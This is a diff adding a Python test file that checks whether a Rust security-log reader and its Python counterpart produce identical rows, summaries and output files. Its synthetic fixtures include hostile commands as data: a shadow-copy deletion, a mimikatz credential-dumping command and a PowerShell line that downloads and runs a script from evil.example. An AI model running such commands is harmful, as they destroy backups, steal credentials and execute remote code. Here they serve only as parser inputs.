@@ -1,0 +1,151 @@
+"""One piece of a log, and a whole file, read by the Rust library and by Python: the same rows,
+summary, columns and log lines, and the same raw_results.json.
+
+    FUSION_RS_TEXTS=<folder of logs, .gz or not>   compares these too; FUSION_RS_BYTES: how much of each"""
+import copy
+import gzip
+import io
+import json
+import os
+import re
+import sys
+import tempfile
+import unittest
+import zipfile
+from unittest import mock
+
+for _p in (os.path.dirname(os.path.abspath(__file__)),
+           os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "modules/backend")):
+    if _p not in sys.path:
+        sys.path.insert(0, _p)
+
+import _optional_deps  # noqa: F401,E402
+from services.fusion import external_logs as X, native  # noqa: E402
+
+TIME = re.compile(r" in \d+s")
+WINDOW = {"start": "2026-12-06T02:00:00Z", "end": "2026-12-06T04:00:00Z"}
+
+
+def lines(rows):
+    return "\n".join(json.dumps(r) for r in rows)
+
+
+SYSMON = [{"time": f"2026-12-06T0{i // 60}:{i % 60:02}:00Z", "host": "WS01", "user": f"u{i % 7}", "Channel": "Microsoft-Windows-Sysmon/Operational",
+           "EventID": 1, "Image": "C:\\Windows\\System32\\vssadmin.exe" if i % 50 == 3 else "C:\\Windows\\System32\\whoami.exe",
+           "CommandLine": "vssadmin delete shadows /all /quiet" if i % 50 == 3 else "whoami /all"} for i in range(400)]
+LOGONS = [{"TimeGenerated": f"2026-12-06T03:{i // 60:02}:{i % 60:02}Z", "Computer": "DC01.corp.local", "Channel": "Security", "EventID": 4625,
+           "TargetUserName": f"user{i}", "IpAddress": "198.51.100.7", "LogonType": 3, "Status": "0xC000006D"} for i in range(150)]
+CLOUDTRAIL = [{"eventTime": f"2026-12-06T03:00:{i:02}Z", "eventSource": "iam.amazonaws.com", "eventName": "CreateAccessKey" if i % 9 == 0 else "ListUsers",
+               "sourceIPAddress": "203.0.113.9", "awsRegion": "us-east-1", "userIdentity": {"type": "IAMUser", "userName": "bob", "arn": "arn:aws:iam::1:user/bob"},
+               "requestParameters": {"userName": "alice"}} for i in range(40)]
+TEXTS = {
+    "sysmon": lines(SYSMON), "logons": lines(LOGONS), "cloudtrail": lines(CLOUDTRAIL),
+    "records": json.dumps({"Records": CLOUDTRAIL}),
+    "csv": "time,src_ip,dst_ip,action,severity,user\n" + "\n".join(
+        f"2026-12-06 0{i % 9}:10:00,10.0.0.{i},192.0.2.8,{'deny' if i % 3 else 'allow'},{'high' if i % 40 == 0 else 'info'},bob{i}" for i in range(90)),
+    "leftovers": lines(SYSMON[:60]) + "\nsomething else from 198.51.100.7 for evil.example\n   \nplain words\n",
+    "syslog": "\n".join(f"Dec  6 03:{i % 60:02}:00 web01 sshd[{i}]: Failed password for root from 198.51.100.{i % 20} port 22 ssh2" for i in range(90)),
+    "text": "We saw 198.51.100.7 on evil.example\nand mimikatz sekurlsa::logonpasswords on WS01\n" * 5,
+    "nothing": "", "spaces": "  \n \n", "deep": "[" * 3000 + "]" * 3000,
+    "odd": '{"time": "2026-12-06T03:00:00Z", "host": "A\\ud83d\\ude00", "n": 1e400, "x": NaN, "big": 123456789012345678901234567890, "l": [1, [2, {"a": null}]]}\n' * 3,
+}
+GIVEN = {
+    "events": ("Windows event log", [{"EventID": 4624, "Computer": "WS01.corp.local", "TimeCreated": f"2026-12-06T03:00:{i:02}Z", "Channel": "Security",
+                                      "TargetUserName": "ann", "TargetDomainName": "CORP", "SubjectUserName": "WS01$", "IpAddress": "10.0.0.4"} for i in range(30)]),
+    "script": ("script", [{"text": "IEX (New-Object Net.WebClient).DownloadString('http://evil.example/a.ps1')", "line": 1, "powershell_command": "x"}]),
+    "mail": ("e-mail", [{"body": "pay to 198.51.100.7 now", "links": "http://evil.example/x", "received": "2026-12-06T03:00:00Z", "from": "a@evil.example"}]),
+}
+
+
+def halves(text):
+    ls = text.splitlines(True)
+    return [text] if len(ls) < 4 else ["".join(ls[:len(ls) // 2]), "".join(ls[len(ls) // 2:])]
+
+
+def run(rust, parts, **o):
+    known, out, said = {}, [], []
+    with mock.patch.object(native, "on", lambda: rust):
+        for p in parts:
+            rows, s = X._read_piece("", "", copy.deepcopy(p), lambda m, level="info": said.append((TIME.sub("", m), level)), use_model=False, known=known, **o)
+            assert rust == (not isinstance(rows, list)), "the other reader took it"
+            out.append((rows.rows() if rust else rows, s))
+    return out, {k: known.get(k) or {} for k in ("mapping", "scales")}, said
+
+
+@unittest.skipIf(native.lib is None, "fusion_rs is not built")
+class Piece(unittest.TestCase):
+    maxDiff = 3000
+
+    def same(self, parts, **o):
+        (a, ka, la), (b, kb, lb) = run(False, parts, **o), run(True, parts, **o)
+        for (ra, sa), (rb, sb) in zip(a, b):
+            for i, (x, y) in enumerate(zip(ra, rb)):
+                x, y = json.dumps(x, default=str), json.dumps(y, default=str)
+                if x != y:
+                    self.fail(f"row {i}\npython {x[:3000]}\nrust   {y[:3000]}")
+            self.assertEqual(len(ra), len(rb))
+            self.assertEqual(json.dumps(sa, default=str), json.dumps(sb, default=str))
+        self.assertEqual(json.dumps(ka), json.dumps(kb))
+        self.assertEqual(la, lb)
+
+    def test_texts(self):
+        for name, text in TEXTS.items():
+            for o in ({}, {"window": WINDOW}, {"quiet": True}, {"where": {"host": "H1", "user": None}, "about": "logs/x.json "}):
+                with self.subTest(name, **o):
+                    self.same(halves(text), **o)
+
+    def test_rows_of_the_file_readers(self):
+        for name, rows in GIVEN.items():
+            for o in ({}, {"window": WINDOW, "where": {"host": "H1", "user": "ann"}}):
+                with self.subTest(name, **o):
+                    self.same([rows, rows], **o)
+
+    def test_a_whole_file(self):
+        z = io.BytesIO()
+        with zipfile.ZipFile(z, "w") as f:
+            for n, t in (("a/sysmon.json", TEXTS["sysmon"]), ("a/fw.csv", TEXTS["csv"]), ("a/run.ps1", "whoami\nvssadmin delete shadows /all /quiet\n"),
+                         ("b/note.txt", TEXTS["text"])):
+                f.writestr(n, t)
+        for name, data in (("x.zip", z.getvalue()), ("s.json", TEXTS["sysmon"].encode()), ("l.json", TEXTS["leftovers"].encode())):
+            for most in (X.MAX_ROWS, 100):
+                got = []
+                for rust in (False, True):
+                    with tempfile.TemporaryDirectory() as d, mock.patch.object(native, "on", lambda: rust), mock.patch.object(X, "MAX_ROWS", most), \
+                            mock.patch.object(X, "PIECE_CHARS", 20_000), mock.patch.object(X, "_room", lambda *a: None), \
+                            mock.patch("services.fusion.part_workers._take", lambda n: 0), \
+                            mock.patch.object(X, "downloads_dir", lambda r: os.path.join(d, "run")):
+                        with open(os.path.join(d, name), "wb") as f:
+                            f.write(data)
+                        said = []
+                        s = X.ingest("", "r", os.path.join(d, name), "auto", lambda m, level="info": said.append((TIME.sub("", m), level)), name=name)
+                        with open(os.path.join(d, "run", "raw_results.json")) as f:
+                            got.append((f.read(), json.dumps(s, default=str), said))
+                with self.subTest(name, most=most):
+                    self.assertEqual(got[0][1:], got[1][1:])
+                    self.assertEqual(json.loads(got[0][0]), json.loads(got[1][0]))
+                    self.assertTrue(got[0][0] == got[1][0], "the files differ")
+
+    def test_a_failure_goes_to_python(self):
+        said = []
+        with mock.patch.object(native, "on", lambda: True), mock.patch.object(native.lib, "read_piece", side_effect=ValueError("x")):
+            rows, _ = X._read_piece("", "", TEXTS["sysmon"], lambda m, level="info": said.append(m), use_model=False)
+        self.assertIsInstance(rows, list)
+        self.assertIn("standard reader", said[0])
+
+    def test_real_logs(self):
+        folder, size = os.getenv("FUSION_RS_TEXTS"), int(os.getenv("FUSION_RS_BYTES") or 1_000_000)
+        if not folder:
+            self.skipTest("FUSION_RS_TEXTS is not set")
+        for name in sorted(os.listdir(folder)):
+            with (gzip.open if ".g" in name or ".ndj" in name or ".json" in name else open)(os.path.join(folder, name), "rb") as f:
+                try:
+                    data = f.read(size)
+                except gzip.BadGzipFile:
+                    with open(os.path.join(folder, name), "rb") as g:
+                        data = g.read(size)
+            with self.subTest(name):
+                self.same(halves(data[:data.rfind(b"\n") + 1].decode("utf-8", "replace")))
+
+
+if __name__ == "__main__":
+    unittest.main()
